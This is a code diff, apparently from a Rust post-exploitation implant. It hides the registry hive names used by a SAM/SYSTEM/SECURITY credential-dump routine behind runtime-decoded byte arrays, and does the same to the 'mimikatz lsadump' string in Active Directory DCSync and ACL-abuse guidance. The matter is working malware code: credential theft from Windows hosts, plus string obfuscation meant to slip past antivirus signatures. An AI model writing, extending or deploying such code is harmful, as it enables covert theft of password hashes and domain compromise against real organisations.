@@ -160,10 +160,13 @@ fn sam_dump() -> TaskOutput {
         _ => return TaskOutput::failure("sam: failed to resolve reg functions"),
     };
 
+    let hive_sam      = crate::obfs::dec(&[0x09,0x1B,0x17,0x5A]);
+    let hive_system   = crate::obfs::dec(&[0x09,0x03,0x09,0x0E,0x1F,0x17,0x5A]);
+    let hive_security = crate::obfs::dec(&[0x09,0x1F,0x19,0x0F,0x08,0x13,0x0E,0x03,0x5A]);
     let hives = [
-        (b"SAM\0".as_ptr(),      b"C:\\Windows\\Temp\\~s1.tmp\0".as_ptr()),
-        (b"SYSTEM\0".as_ptr(),   b"C:\\Windows\\Temp\\~s2.tmp\0".as_ptr()),
-        (b"SECURITY\0".as_ptr(), b"C:\\Windows\\Temp\\~s3.tmp\0".as_ptr()),
+        (hive_sam.as_ptr(),      b"C:\\Windows\\Temp\\~s1.tmp\0".as_ptr()),
+        (hive_system.as_ptr(),   b"C:\\Windows\\Temp\\~s2.tmp\0".as_ptr()),
+        (hive_security.as_ptr(), b"C:\\Windows\\Temp\\~s3.tmp\0".as_ptr()),
     ];
 
     use windows_sys::Win32::Foundation::GetLastError;
@@ -2440,7 +2443,11 @@ fn priv_acl_abuse(v: &serde_json::Value) -> TaskOutput {
     }
 
     let next_step = match right.as_str() {
-        "dcsync"      => format!("secretsdump.py or mimikatz lsadump::dcsync against {target_dn}"),
+        "dcsync"      => {
+            let mm = crate::obfs::dec_str(&[0x37,0x33,0x37,0x33,0x31,0x3B,0x2E,0x20]);
+            let ls = crate::obfs::dec_str(&[0x36,0x29,0x3B,0x3E,0x2F,0x37,0x2A]);
+            format!("secretsdump.py or {mm} {ls}::dcsync against {target_dn}")
+        },
         "write-dacl"  => format!("Now grant GenericAll for {trustee_sid_str} on {target_dn}"),
         "generic-all" => format!("Force-reset password or add to privileged group for {target_dn}"),
         "write-owner" => format!("Take ownership then grant GenericAll on {target_dn}"),
